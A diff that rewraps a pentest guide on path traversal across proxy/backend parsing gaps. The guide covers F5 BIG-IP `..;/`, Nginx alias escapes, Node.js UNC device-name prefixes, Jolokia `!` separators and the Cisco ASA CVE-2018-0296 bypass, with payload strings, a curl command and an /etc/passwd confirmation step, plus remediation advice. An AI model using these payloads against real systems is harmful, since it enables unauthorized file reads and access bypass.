@@ -2,11 +2,16 @@
 
 ## Overview
 
-Traversal techniques exploiting interpretation gaps between stack components — proxies, web servers, app frameworks, OS APIs — each applying different normalization/parsing. Beyond classic `../`: unconventional chars (`..;/`, `!`) or platform constructs (Windows device names, UNC) passing sanitization but resolving to traversals in backend.
+Traversal techniques exploiting interpretation gaps between stack components —
+proxies, web servers, app frameworks, OS APIs — each applying different
+normalization/parsing. Beyond classic `../`: unconventional chars (`..;/`, `!`)
+or platform constructs (Windows device names, UNC) passing sanitization but
+resolving to traversals in backend.
 
 Common in:
 
-- Reverse proxy setups where proxy/backend parse semicolons or trailing slashes differently
+- Reverse proxy setups where proxy/backend parse semicolons or trailing slashes
+  differently
 - Java management endpoints using non-standard delimiters
 - Network appliances with auth based on path prefix not resolved path
 - Node.js on Windows using `path.join()` with UNC base
@@ -26,7 +31,9 @@ Common in:
 
 ## Variant 1: `..;/` Reverse Proxy Interpretation Gap (F5 BIG-IP → Java Servlet)
 
-F5 BIG-IP TMUI runs Tomcat behind reverse proxy. Proxy treats `..;` as opaque segment. Java backend treats `;` as path-parameter delimiter: strips `;` to next `/` → bare `..` = parent traversal. Proxy ACL restricting `/tmui/` bypassed.
+F5 BIG-IP TMUI runs Tomcat behind reverse proxy. Proxy treats `..;` as opaque
+segment. Java backend treats `;` as path-parameter delimiter: strips `;` to next
+`/` → bare `..` = parent traversal. Proxy ACL restricting `/tmui/` bypassed.
 
 Applies to any Tomcat/Jetty/WildFly behind proxy not normalizing semicolons.
 
@@ -54,7 +61,8 @@ Host: target.example.com
 
 ## Variant 2: Nginx `alias` Trailing-Slash Directory Escape
 
-Nginx `alias` = string substitution, not path-level resolution. Mismatched trailing-slash or raw `../` forwarded → traversal escapes alias root.
+Nginx `alias` = string substitution, not path-level resolution. Mismatched
+trailing-slash or raw `../` forwarded → traversal escapes alias root.
 
 ```nginx
 location /assets/ {
@@ -90,7 +98,9 @@ Or use `root` instead of `alias`, ensure trailing-slash consistency.
 
 ## Variant 3: Node.js Windows UNC Path Device-Name Prefix Stripping
 
-Windows reserved device names (`CON`, `PRN`, `AUX`, `NUL`, `COM1`–`COM9`, `LPT1`–`LPT9`) get special path-resolution treatment. CVE-2025-27210 patched `path.normalize()`, but UNC base via `path.join()` still strips prefix:
+Windows reserved device names (`CON`, `PRN`, `AUX`, `NUL`, `COM1`–`COM9`,
+`LPT1`–`LPT9`) get special path-resolution treatment. CVE-2025-27210 patched
+`path.normalize()`, but UNC base via `path.join()` still strips prefix:
 
 ```javascript
 const path = require('path');
@@ -116,7 +126,8 @@ serveFile('\\\\server\\public\\uploads', 'CON:../../../private/passwords.txt');
 // Reads: \\server\private\passwords.txt
 ```
 
-Applicable: `CON`, `PRN`, `AUX`, `NUL`, `COM1`–`COM9`, `LPT1`–`LPT9`, superscript Unicode variants.
+Applicable: `CON`, `PRN`, `AUX`, `NUL`, `COM1`–`COM9`, `LPT1`–`LPT9`,
+superscript Unicode variants.
 
 Use Caido Replay or `curl --path-as-is` — browsers/default curl may normalize.
 
@@ -124,7 +135,9 @@ Use Caido Replay or `curl --path-as-is` — browsers/default curl may normalize.
 
 ## Variant 4: Jolokia `!` MBean Path Separator (Java JMX)
 
-Jolokia HTTP-to-JMX bridge exposes MBeans via paths. Argument segment: Jolokia parses `!` as dir separator → inject FS paths using `!` instead of `/`. Standard filters block `/`, `\`, `%2f`, `%5c`, `../` but miss `!`.
+Jolokia HTTP-to-JMX bridge exposes MBeans via paths. Argument segment: Jolokia
+parses `!` as dir separator → inject FS paths using `!` instead of `/`. Standard
+filters block `/`, `\`, `%2f`, `%5c`, `../` but miss `!`.
 
 `DiagnosticCommand` MBean unauth by default → unauth LFI in single GET.
 
@@ -158,7 +171,8 @@ Host: target.example.com
 2. `/jolokia/list` for `com.sun.management:type=DiagnosticCommand`
 3. LFI payload — `root:x:0:0` confirms
 
-**Remediation:** Disable unauth Jolokia; restrict `DiagnosticCommand` in `jolokia-access.xml`; whitelist MBean ops.
+**Remediation:** Disable unauth Jolokia; restrict `DiagnosticCommand` in
+`jolokia-access.xml`; whitelist MBean ops.
 
 ---
 
@@ -169,7 +183,8 @@ Cisco ASA/FTD URL prefixes for auth zones:
 - `/+CSCOU+/` — unauth (outside)
 - `/+CSCOE+/` — auth (inside)
 
-ACL evaluated against initial prefix. Start unauth zone, `/../` up, descend into auth zone. **CVE:** CVE-2018-0296
+ACL evaluated against initial prefix. Start unauth zone, `/../` up, descend into
+auth zone. **CVE:** CVE-2018-0296
 
 ```http
 GET /+CSCOU+/../+CSCOE+/files/file_list.json?path=%2bCSCOE%2b HTTP/1.1
@@ -182,15 +197,18 @@ Host: target.example.com
 curl -sk "https://target.example.com/+CSCOU+/../+CSCOE+/files/file_list.json?path=%2bCSCOE%2b"
 ```
 
-**Affected:** ASA 5500/5500-X, ASA Services Module, ASA 1000V, ASAv, Firepower 2100/4100/9300, 3000 Series ISA, FTDv.
+**Affected:** ASA 5500/5500-X, ASA Services Module, ASA 1000V, ASAv, Firepower
+2100/4100/9300, 3000 Series ISA, FTDv.
 
-**Remediation:** Apply cisco-sa-20180606-asaftd. Restrict mgmt UI to trusted IPs.
+**Remediation:** Apply cisco-sa-20180606-asaftd. Restrict mgmt UI to trusted
+IPs.
 
 ---
 
 ## Validation
 
-LFI variants (1, 2, 4): confirm with `/etc/passwd` first. Auth-bypass (3, 5): demonstrate access to auth-required resource.
+LFI variants (1, 2, 4): confirm with `/etc/passwd` first. Auth-bypass (3, 5):
+demonstrate access to auth-required resource.
 
 **Variant 1 (BIG-IP):**
 
@@ -232,9 +250,15 @@ curl -sk "https://target.example.com/+CSCOU+/../+CSCOE+/files/file_list.json?pat
 
 ## Key Takeaways
 
-1. **Proxy–backend gaps** (`..;/`): proxy/backend parse semicolons differently. Test `..;/` against Java apps behind proxy.
-2. **Nginx `alias`**: text substitution not path validation. Use `--path-as-is` or Caido Replay raw mode.
-3. **Windows Node.js UNC + device names**: `path.normalize()` patched; `path.join()` UNC not. Test `CON:../../`, `PRN:../../`, `AUX:../../`.
-4. **Non-standard separators** (Jolokia `!`): filters focus on `/`, `\` — miss app-specific separators. ID backend path-parsing rules.
-5. **Auth boundary tricks** (Cisco ASA): prefix-based ACL fragile when `/../` not normalized pre-check.
-6. Variants 1, 4, 5 = single unauth GET. Prioritize on internet-exposed mgmt interfaces.
+1. **Proxy–backend gaps** (`..;/`): proxy/backend parse semicolons differently.
+   Test `..;/` against Java apps behind proxy.
+2. **Nginx `alias`**: text substitution not path validation. Use `--path-as-is`
+   or Caido Replay raw mode.
+3. **Windows Node.js UNC + device names**: `path.normalize()` patched;
+   `path.join()` UNC not. Test `CON:../../`, `PRN:../../`, `AUX:../../`.
+4. **Non-standard separators** (Jolokia `!`): filters focus on `/`, `\` — miss
+   app-specific separators. ID backend path-parsing rules.
+5. **Auth boundary tricks** (Cisco ASA): prefix-based ACL fragile when `/../`
+   not normalized pre-check.
+6. Variants 1, 4, 5 = single unauth GET. Prioritize on internet-exposed mgmt
+   interfaces.
